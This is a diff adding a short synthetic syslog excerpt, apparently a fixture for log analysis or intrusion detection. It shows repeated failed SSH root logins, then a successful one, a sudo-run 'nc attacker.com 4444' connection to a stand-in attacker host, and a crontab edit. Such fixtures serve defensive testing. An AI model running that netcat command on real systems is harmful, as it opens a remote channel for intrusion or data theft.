@@ -1,0 +1,6 @@
+Jan 10 02:05:13 server sshd[1234]: Failed password for root from 10.0.0.5 port 5555 ssh2
+Jan 10 02:05:15 server sshd[1234]: Failed password for root from 10.0.0.5 port 5555 ssh2
+Jan 10 02:05:17 server sshd[1234]: Failed password for root from 10.0.0.5 port 5555 ssh2
+Jan 10 02:05:19 server sshd[1234]: Accepted password for root from 10.0.0.5 port 5555 ssh2
+Jan 10 02:05:21 server sudo: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/nc attacker.com 4444
+Jan 10 03:10:00 server sudo: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=crontab -e
